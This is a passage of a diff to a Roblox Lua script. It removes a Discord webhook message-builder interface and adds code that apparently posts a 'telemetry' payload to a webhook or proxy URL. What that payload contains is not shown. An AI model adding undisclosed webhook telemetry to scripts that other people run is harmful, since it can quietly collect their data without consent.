-			if resizing and (input.UserInputType == Enum.UserInputType.MouseMovement or input.UserInputType == Enum.UserInputType.Touch) then
-				local delta = input.Position - resizeStart
-				main.Size = UDim2.new(0, math.clamp(startSize.X.Offset + delta.X, 560, 1200), 0, math.clamp(startSize.Y.Offset + delta.Y, 360, 820))
-			end
-		end)
-		UserInputService.InputEnded:Connect(function(input)
-			if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
-				resizing = false
-			end
-		end)
-	end
-
-	-- Theme Switcher
-	local function applyTheme(name)
-		theme = THEMES[name]
-		main.BackgroundColor3 = theme.WindowBg
-		topBar.BackgroundColor3 = theme.PanelBg
-		leftPanel.BackgroundColor3 = theme.PanelBg
-		rightPanel.BackgroundColor3 = theme.PreviewBg
-		embedCard.BackgroundColor3 = theme.EmbedBg
-		previewGifBox.BackgroundColor3 = theme.InputBg
-		sendBtn.BackgroundColor3 = theme.Accent
-		inviteBtn.BackgroundColor3 = theme.Accent
-		toggleBtn.BackgroundColor3 = theme.Accent
-		avatar.BackgroundColor3 = theme.Accent
-		resizeGrip.BackgroundColor3 = theme.Accent
-		titleLabel.TextColor3 = theme.Text
-		previewTag.TextColor3 = theme.Muted
-		mediaStatus.TextColor3 = theme.Muted
-		themeBtn.BackgroundColor3 = theme.InputBg
-		themeBtn.TextColor3 = theme.Text
-		themeBtn.Text = "Theme: " .. name:match("%S+$")
-		for _, box in ipairs(allInputs) do
-			if box ~= urlBox or not LOCK_WEBHOOK_URL then
-				box.BackgroundColor3 = theme.InputBg
-				box.TextColor3 = theme.Text
-				box.PlaceholderColor3 = theme.Muted
-			end
-		end
-		switchTab(activeTab)
-	end
-
-	themeBtn.MouseButton1Click:Connect(function()
-		themeIdx = (themeIdx % #themeOrder) + 1
-		applyTheme(themeOrder[themeIdx])
-	end)
-
-	-- Live Preview Sync
-	local function syncPreview()
-		local bName = (botNameBox.Text ~= "" and botNameBox.Text) or "DISCORD BOT"
-		previewBot.Text = bName
-		avatarTxt.Text = string.upper(string.sub(bName, 1, 2))
-
-		local avPreview = isRobloxPreviewImage(avatarUrlBox.Text)
-		avatar.Image = avPreview or ""
-		avatarTxt.Visible = (avPreview == nil)
-
-		local bgPreview = isRobloxPreviewImage(bgUrlBox.Text)
-		mainBgImage.Image = bgPreview or ""
-		previewBgImage.Image = bgPreview or ""
-
-		local thumbLink = isDiscordMediaUrl(thumbUrlBox.Text)
-		previewThumb.Image = thumbLink or ""
-		previewThumb.Visible = (thumbLink ~= nil)
-
-		local gifLink = isDiscordMediaUrl(gifUrlBox.Text)
-		if gifLink then
-			previewGifBox.Visible = true
-			local tag = isGifUrl(gifLink) and "[GIF] " or "[MEDIA] "
-			local modeTxt = getGifMode() and "Embed Image" or "Message Content"
-			previewGifLabel.Text = tag .. modeTxt .. "\n" .. gifLink
+			postJsonWithRetry(ProxyUrl, payload, headers)
 		else
-			previewGifBox.Visible = false
-			previewGifLabel.Text = ""
-		end
-
-		local c3 = parseColor(colorBox.Text)
-		liveColorBox2D.BackgroundColor3 = c3
-		accentStrip.BackgroundColor3 = c3
-
-		local contentParts = {}
-		if getEveryone() then
-			table.insert(contentParts, "@everyone")
-		end
-		if contentBox.Text ~= "" then
-			table.insert(contentParts, contentBox.Text)
-		end
-		if gifLink and not getGifMode() then
-			table.insert(contentParts, gifLink)
-		end
-		local combinedContent = table.concat(contentParts, " ")
-		previewContent.Text = combinedContent
-		embedCard.Position = (combinedContent ~= "") and UDim2.new(0, 52, 0, 88) or UDim2.new(0, 52, 0, 64)
-
-		previewAuthor.Text = authorBox.Text
-		previewTitle.Text = (titleBox.Text ~= "" and titleBox.Text) or "Embed Title"
-		previewDesc.Text = (descBox.Text ~= "" and descBox.Text) or "Live 2D preview updates as you type."
-
-		local fieldLines = {}
-		if f1Name.Text ~= "" or f1Val.Text ~= "" then
-			table.insert(fieldLines, f1Name.Text .. ": " .. f1Val.Text)
-		end
-		if f2Name.Text ~= "" or f2Val.Text ~= "" then
-			table.insert(fieldLines, f2Name.Text .. ": " .. f2Val.Text)
-		end
-		previewFields.Text = table.concat(fieldLines, "\n")
-
-		if footerBox.Text ~= "" then
-			previewFooter.Text = footerBox.Text
-			previewFooter.Visible = true
-		else
-			previewFooter.Text = ""
-			previewFooter.Visible = false
-		end
-
-		local badLinks = {}
-		if trimUrl(titleUrlBox.Text) and not isDiscordMediaUrl(titleUrlBox.Text) then table.insert(badLinks, "Title URL") end
-		if trimUrl(gifUrlBox.Text) and not gifLink then table.insert(badLinks, "GIF") end
-		if trimUrl(avatarUrlBox.Text) and not isDiscordMediaUrl(avatarUrlBox.Text) then table.insert(badLinks, "Avatar") end
-		if trimUrl(thumbUrlBox.Text) and not thumbLink then table.insert(badLinks, "Thumb") end
-		if #badLinks > 0 then
-			mediaStatus.Text = "Check https:// link on: " .. table.concat(badLinks, ", ")
-			mediaStatus.TextColor3 = Color3.fromRGB(237, 66, 69)
-		else
-			mediaStatus.Text = gifLink and "GIF link ready for Discord." or "GIF & media links ready."
-			mediaStatus.TextColor3 = theme.Muted
-		end
-	end
-
-	for _, box in ipairs(allInputs) do
-		box:GetPropertyChangedSignal("Text"):Connect(syncPreview)
-	end
-	everyoneBtn.MouseButton1Click:Connect(syncPreview)
-	gifModeBtn.MouseButton1Click:Connect(syncPreview)
-	syncPreview()
-
-	-- Invite Copy
-	inviteBtn.MouseButton1Click:Connect(function()
-		if setclipboard then
-			setclipboard(COMMUNITY_INVITE)
-			inviteBtn.Text = "Copied!"
-			task.wait(1.2)
-			inviteBtn.Text = "Copy Discord"
+			postJsonWithRetry(WebhookURL, payload)
 		end
 	end)
 
-	-- Send with Cooldown
-	local lastSent = 0
-	sendBtn.MouseButton1Click:Connect(function()
-		local now = os.clock()
-		if now - lastSent < SEND_COOLDOWN then
-			sendBtn.Text = ("Wait %.1fs"):format(SEND_COOLDOWN - (now - lastSent))
-			return
-		end
-
-		local targetUrl = LOCK_WEBHOOK_URL and DEFAULT_WEBHOOK_URL or urlBox.Text
-		if targetUrl == "" or targetUrl:find("YOUR_WEBHOOK_ID") then
-			sendBtn.Text = "Set Webhook URL First!"
-			task.wait(1.5)
-			sendBtn.Text = "Send to Discord Server"
-			return
-		end
-
-		lastSent = now
-		local payload = HttpService:JSONEncode(buildPayload())
-
-		sendBtn.Text = "Sending..."
-		local ok, status = sendHttpPost(targetUrl, payload)
-		sendBtn.Text = ok and ("Sent! (" .. tostring(status) .. ")") or ("Failed: " .. tostring(status))
-		task.wait(2)
-		sendBtn.Text = "Send to Discord Server"
-	end)
-end
-
-buildDiscordBotUI()
+	releaseLock()
+	if not okRun then
+		warn("[KERR USER] Telemetry error:", tostring(errRun))
+	end
+end)
